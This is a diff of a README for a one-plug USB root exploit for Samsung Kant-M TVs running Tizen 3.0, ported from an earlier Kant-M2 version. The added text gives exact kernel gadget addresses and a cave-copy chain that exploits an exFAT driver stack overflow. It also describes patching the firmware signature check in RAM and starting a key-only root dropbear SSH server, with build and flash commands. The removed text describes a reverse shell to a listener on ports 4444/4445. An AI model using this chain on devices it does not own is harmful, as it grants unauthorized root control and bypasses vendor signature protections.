@@ -1,178 +1,192 @@
 # samsung-tv-usb-root-kant-m2
 
-Kant-M2 port of [Luminger/samsung-tv-usb-root](https://github.com/Luminger/samsung-tv-usb-root).
+Kant-M port of [Luminger/samsung-tv-usb-root](https://github.com/Luminger/samsung-tv-usb-root).
 
-One-plug USB root for the Samsung 2018 Kant-M2 platform running Tizen 4.0,
-developed and physically validated on:
+One-plug USB root for the Samsung 2017 Frame on the Kant-M platform running
+Tizen 3.0, validated on:
 
 ```text
-Model:    QE49Q6FNA
-Platform: 18_KANTM2_QTV
-Firmware: T-KTM2DEUC 1400.2
-Tizen:    4.0
-Kernel:   Linux 4.1.10 ARMv7
+Device:   2017 Samsung Frame (Kant-M platform)
+Firmware: T-KTMAKUC 1410.1 (TIZEN-3.0-TRUNK2017-KantM-RELEASE)
+Tizen:    3.0.0, build T-KTMAKUC-REL-202602251505
+Kernel:   Linux 4.1.10 ARMv7, base 0xc0008000
 ```
+
+Boot the TV with the crafted USB stick inserted, then connect as root over SSH:
+
+```text
+$ ssh -i ~/.ssh/id_ed25519 root@192.168.1.40
+uid=0(root) gid=0(root) groups=0(root),29(audio),6505(pulse-access),6506(pulse-rt)
+Linux Samsung 4.1.10 #1 SMP PREEMPT Wed Jun 11 23:42:23 UTC 2025 armv7l GNU/Linux
+```
+
+The installed `org.tizen.art-app` system RPM was confirmed via `pkgcmd` at
+version `0.9.1` (binaries under `/usr/apps/org.tizen.art-app/bin/`).
 
 The USB has two partitions:
 
-1. a from-scratch exFAT filesystem whose crafted `num_ext` entry triggers the
-   shipped Samsung exFAT driver's stack overflow;
-2. a normal FAT32 partition used as a writable proof volume.
+1. an 8 MiB exFAT filesystem whose crafted `num_ext` entry triggers the shipped
+   Samsung exFAT driver's stack overflow;
+2. a 64 MiB FAT16 payload partition carrying a static `dropbearmulti`, the
+   operator's `authorized_keys`, and the `stage1.sh` bootstrap.
 
 The kernel chain is calibration-free: it uses an untouched runtime `ip`
 pointer, copies a stage into an unreferenced fixed core-text cave, flushes the
-cache, invokes the signed `/bin/bash` through `call_usermodehelper`, and parks
-the corrupted task with `schedule_timeout_uninterruptible`. No UART,
-Developer Mode, pairing, device-specific stack address, firmware rewrite or
-module padding is required.
-
-## Status
-
-Physically verified on the TV above:
-
-```text
-interactive Bash: uid=0(root)
-Linux Samsung 4.1.10 armv7l
-```
-
-The USB stick must be connected for every cold boot. Root is re-established
-from the stick each time; there is no persistent boot hook and nothing survives
-a restart.
-
-Operational note: on the validated unit, leaving the stick inserted across
-several boots produced a reboot loop. Remove it once the shell is established.
-Reinserting it while the TV is running does not trigger the chain again; the
-next boot needs the stick again.
+cache, patches the UEP signature gate in RAM, invokes the signed `/bin/bash`
+through `call_usermodehelper`, and parks the corrupted task with
+`schedule_timeout_uninterruptible`. No UART, Developer Mode, pairing,
+device-specific stack address, firmware rewrite or module padding is required.
 
 ## Build a stick
 
-Requires Python 3.11 or newer and Clang with ARM integrated-assembler support.
+Requires Python 3.11 or newer, `pyelftools==0.33`, `capstone==5.0.9`, Clang
+with ARM integrated-assembler support, and `mtools` (`mformat`, `mcopy`,
+`mdir`) for the FAT16 payload partition.
+
+The default build is the validated `dropbear` variant for the `kant-m` target:
 
 ```sh
 python3 -m venv .venv
 . .venv/bin/activate
 python -m pip install -r requirements.txt
-python -m unittest discover -s tests -v
-python tools/build.py --variant umh-boot --beacon LISTENER_IP:4444
+python tools/build.py --authorized-keys ~/.ssh/id_ed25519.pub
 ```
 
-Replace `LISTENER_IP` with the address the TV can reach. There is no default
-listener. The stage waits on port 4444 and opens the reverse shell on 4445.
-
-Output is `out/umh-boot/usb.img`, its component files and `manifest.json` with
-sizes and SHA-256 hashes. Existing output directories are refused. The build
-writes regular files only; it does not connect to a TV or flash a disk.
+`--target kant-m` and `--variant dropbear` are the defaults and may be omitted.
+`--authorized-keys` defaults to `~/.ssh/id_ed25519.pub`. Output is
+`out/kant-m-dropbear/usb.img`, together with its component files and
+`manifest.json` recording sizes and SHA-256 hashes. Existing output directories
+are refused. The build writes regular files only; it does not connect to a TV
+or flash a disk.
 
 Flash the image to the whole USB device:
 
 ```sh
-sudo dd if=out/umh-boot/usb.img of=/dev/sdX bs=4M conv=fsync status=progress
+sudo dd if=out/kant-m-dropbear/usb.img of=/dev/sdX bs=4M conv=fsync status=progress
 sync
 ```
 
 On macOS, `tools/write_usb.sh` performs the same write with an explicit
 confirmation and refuses internal disks.
 
-### Connecting to the root shell
-
-**You do not connect directly to `<TV_IP>:4445`.** This exploit uses a reverse shell: the TV initiates an outbound connection to the listener running on your computer.
-
-The two ports have different purposes:
-
-| Port | Purpose |
-|---|---|
-| `4444` | Beacon endpoint configured with `--beacon LISTENER_IP:4444` |
-| `4445` | Reverse shell connection from the TV to your computer |
-
-After building and flashing the USB image, start the host-side relay **before powering on the TV**:
+Cold-boot the TV with the stick inserted (unplug from mains for ~3 minutes
+first). Then:
 
 ```sh
-python lab/relay_shell_4445.py --bind 0.0.0.0 --port 4445 \
-  --log out/root_shell.log --commands out/cmds.txt
+ssh -i ~/.ssh/id_ed25519 root@TV_IP
 ```
 
-Make sure `LISTENER_IP` is reachable from the TV and that your computer's firewall permits the required incoming connections.
-
-The TV attempts to establish the reverse shell once per cold boot. Nothing is
-installed on the TV: no SSH service, no shell listener, no boot hook.
-
-On the physically validated configuration, the resulting Bash session runs as `uid=0(root)`.
-
-**Important:** Remove the USB stick once the shell is established. Leaving it inserted across multiple boots caused a reboot loop on the tested device.
-
-For the complete procedure, see [docs/USB-STICK.md](docs/USB-STICK.md).
+The reference validated image in `out/kant-m-dropbear/usb.img` has SHA-256
+`89b77d10c6b29775eb88ed74c819e961bbec409e66fb8fa7f3a33ed5c860aee4` for its
+operator key. Rebuilds can differ in p2 metadata (mtools timestamps/serial) and
+a different authorized key also changes the p2/USB hash; compare stage, cave
+and p1 hashes when reproducing.
 
 ## What one plug does
 
-1. storaged mounts and enumerates p1 (exFAT).
-2. The `num_ext` overflow reaches `ffsReadDir`'s saved registers.
-3. The fixed kernel chain copies the stage to the unreferenced cave
-   `0xc0008358..0xc0009000`, flushes the cache and jumps to it.
-4. The stage starts the signed `/bin/bash` with `UMH_NO_WAIT`. The default
-   `umh-boot` stage writes no kernel text and relies on the stock signed bash;
-   the `umh` variant patches the UEP verifier in RAM if bash is blocked.
-5. Bash connects back to the listener on port 4445 with an interactive root
-   shell.
-6. Removing the stick and power-cycling the TV clears the stage and the
-   shell. Nothing is written to the TV firmware.
+1. p1 (8 MiB exFAT `TRIG`) is mounted/enumerated by storaged, hitting the
+   `num_ext` overflow in `ffsReadDir` (`exfat_core.ko`).
+2. The cave-copy chain runs:
+   `ldm ip` (`0xc051adec`) → trampoline (`0xc0417e58`) → copy window
+   (`0xc0100904`) → `memcpy` (`0xc023e740`) writes the blob to `0xc00083d8`,
+   saves the advanced `r1`, flushes the cache, and jumps to the payload in the
+   cave.
+3. The payload patches the UEP gate (`0xc0211c70` → `mov r0,#2; bx lr`) and
+   calls `call_usermodehelper("/bin/bash", ["-c", cmd], NULL, 0)` with the
+   86-byte kernel command, then parks the corrupted task.
+4. The kernel command mounts `/dev/sda2` at `/mnt` and sources `stage1.sh`.
+5. `stage1.sh` detaches p1, copies dropbear into `/opt/bin`, installs
+   `authorized_keys` and host keys under `/opt/etc/dropbear`, and starts
+   key-only root `dropbear` on `0.0.0.0:22`.
+6. Removing the stick and power-cycling clears the RAM UEP patch and the
+   injected chain. Nothing is written to the TV firmware.
 
 ## Disk layout
 
 | partition | format | contents |
 |---|---|---|
-| p1 | 8 MiB exFAT | from-scratch crafted trigger (`tools/mk_trigger.py`) |
-| p2 | 64 MiB FAT32 | empty proof volume |
+| p1 | 8 MiB exFAT (type `0x07`, LBA 2048) | from-scratch crafted trigger |
+| p2 | 64 MiB FAT16 (type `0x0e`, LBA 18432) | `dropbearmulti`, `authorized_keys`, `stage1.sh`, `parseinfo.sh` |
 
-p2 is a plain FAT32 volume. The historical `proof` stage wrote
-`ROOT_PROOF.txt` to mounted vfat/exfat volumes; the current `umh-boot` stage
-does not depend on p2.
+p2 is formatted FAT16 on purpose: the Linux vfat driver rejects FAT32 volumes
+below the 65 525-cluster minimum. It is not auto-mounted by storaged; the
+kernel command mounts `/dev/sda2` itself.
 
-## Exact target constants
+## Exact Kant-M target constants
 
-All addresses come from the shipped T-KTM2DEUC `kernel.bin`, never from a lab
-kernel:
+All addresses come from the shipped T-KTMAKUC `kernel.bin`, cross-checked via
+`__ksymtab`, never from a lab kernel:
 
 | purpose | address |
 |---|---:|
 | cave backing range | `0xc0008358..0xc0009000` |
 | cave copy destination | `0xc00083d8` |
-| `ldm ip,{r2,r3,r4,r7,r8,sb,sl,sp,lr,pc}` | `0xc04dde3c` |
-| copy window (`r2=r4; r1=ip; r0=r6; blx r3`) | `0xc010598c` |
-| post-copy r1 saver | `0xc00a5c44` |
-| stage0 flush wrapper | `0xc0012954` |
-| `v7_coherent_kern_range` | `0xc001cba8` |
-| `memcpy` | `0xc01fa720` |
-| UEP verification gate | `0xc01cdecc` |
-| `call_usermodehelper` | `0xc0039a78` |
-| `schedule_timeout_uninterruptible` | `0xc04cc05c` |
+| `ldm ip,{r2,r3,r4,r7,r8,sb,sl,sp,lr,pc}` | `0xc051adec` |
+| trampoline (`mov r6,r4; blx r9`) | `0xc0417e58` |
+| copy window (`r2=r5; r1=ip; r0=r6; blx r3`) | `0xc0100904` |
+| copy-window exit (`sub sp,fp,#0x24`, 9-reg pop) | `0xc0100720` |
+| save-`r1` gadget | `0xc00a27b8` |
+| flush wrapper | `0xc001254c` |
+| `v7_coherent_kern_range` | `0xc001bfbc` |
+| `memcpy` | `0xc023e740` |
+| UEP gate (`SfdUepVerifyFileSignature`) | `0xc0211c70` |
+| `call_usermodehelper` | `0xc00389c4` |
+| `schedule_timeout_uninterruptible` | `0xc0506f44` |
+| injection offset | 1420 (`0x58c`) |
 
-The injection offset is 1420 (`0x58c`). It is derived from the Kant-M2
-`ffsReadDir` frame layout, not copied from another profile. See
-[research/findings/kant-m2-chain.md](research/findings/kant-m2-chain.md).
+Kant-M's copy window takes its length from `r5`, which the `ldm ip` frame does
+not load. The length is staged through the overflow-saved `r5` slot (stream
+offset 524), and the two-instruction trampoline produces `r6 = r4` (destination)
+before calling the copy window via `r9`. Because the copy-window exit is a
+9-register pop, the cave layout shifts 4 bytes (`STORE_FRAME = CAVE+36`,
+`FULL = CAVE+108`). The vulnerable `exfat_core.ko` is byte-identical across
+the Kant family and the injection offset remains 1420.
+
+See [research/findings/kant-m-chain.md](research/findings/kant-m-chain.md) and
+[docs/USB-STICK.md](docs/USB-STICK.md).
+
+## Key findings and caveats
+
+* **Kernel command size is the critical budget.** The injected exFAT
+  name-stream overflow must stay ≲ 1.85 KB. A ~2.07 KB command reboot-looped
+  the TV with a kernel oops. Keep the command tiny (86 bytes proven) and put
+  all logic on p2.
+* **p2 is not auto-mounted.** A glob over `/opt/media/*` found nothing; the
+  kernel command mounts `/dev/sda2` itself.
+* **The stick is required on each cold boot.** The UEP patch is RAM-only and
+  the injected chain vanishes on power-off. Root is re-established from the
+  stick each boot.
+* **Remove the stick once the shell is established.** Leaving it inserted
+  across boots caused reboot loops on the validated unit.
+* Persistent state under `/opt` (`/opt/bin/dropbearmulti`,
+  `/opt/etc/dropbear/*`) survives; host keys are generated once and preserved.
+* Only signed `/bin/bash` is invoked via `call_usermodehelper`; dropbear is
+  unsigned and runs because the UEP gate is patched in RAM.
+* **macOS read gotcha:** read the stick with `/dev/diskN` (buffered); raw
+  `/dev/rdiskN` returned stale/empty data on the test host. The first 8 MiB
+  hash is meaningless after macOS remounts p1 (`TRIG`) and rewrites its boot
+  sector; use the MBR gap (offset 2048) / first 1 MiB instead.
+* Use only on hardware you own. A wrong address can hang or reboot the TV.
 
 ## Which devices does this cover?
 
-This is a port for the Kant-M2 platform, not for one TV only. The exFAT
-`num_ext` overflow is present in the Kant-M2 driver, and the exFAT module is
-byte-identical across the firmware family checked here. Other Kant-M2 models
-running T-KTM2DEUC share the same code path.
-
-The kernel addresses and frame offsets, however, are tied to the kernel image.
-A different Kant-M2 firmware release must be checked against its own
-`kernel.bin`; if the kernel is identical the constants apply, otherwise they
-must be re-derived. The port has been physically validated only on
-QE49Q6FNA with T-KTM2DEUC 1400.2. See
+The exFAT `num_ext` overflow is present in the shipped Kant `exfat_core.ko`
+and the module is byte-identical across the Kant family checked here. The
+kernel addresses, trampoline and frame layout, however, are tied to the
+T-KTMAKUC 1410.1 kernel image. A different Kant-M firmware release must be
+checked against its own `kernel.bin`; if the kernel is identical the constants
+apply, otherwise they must be re-derived. The port has been physically
+validated only on the 2017 Samsung Frame with T-KTMAKUC 1410.1. See
 [docs/FIRMWARE-COMPATIBILITY.md](docs/FIRMWARE-COMPATIBILITY.md).
 
 ## Repository layout
 
 ```text
-tools/                 image, trigger, cave and kernel-stage builders
-payload/               payload notes; stage code is generated by tools/
-lab/                   host-side shell relay and report decoder
-research/findings/      frame geometry, gadget addresses and static analysis
-docs/                   compatibility, provenance and operator notes
-tests/                  offline packaging and image checks
+tools/                 image, trigger, cave, stage and dropbear-volume builders
+payload/               dropbear binary and p2 bootstrap scripts
+research/findings/     Kant-M frame geometry, gadget addresses and static analysis
+docs/                  compatibility, provenance and operator notes
+tests/                 offline packaging and image checks
 ```
 
 ## Public prerequisites not included
@@ -185,10 +199,10 @@ To rebuild addresses for another firmware, provide your legally obtained
 
 ## Credits
 
-The original USB-root research, the exFAT `num_ext` trigger builder and the
-fixed-cave approach come from
+The original USB-root research, the exFAT `num_ext` trigger builder, the
+fixed-cave approach and the static dropbear payload come from
 [Luminger/samsung-tv-usb-root](https://github.com/Luminger/samsung-tv-usb-root).
-This repository adapts that work to the Kant-M2 platform.
+This repository adapts that work to the Kant-M platform.
 
 ## License
 
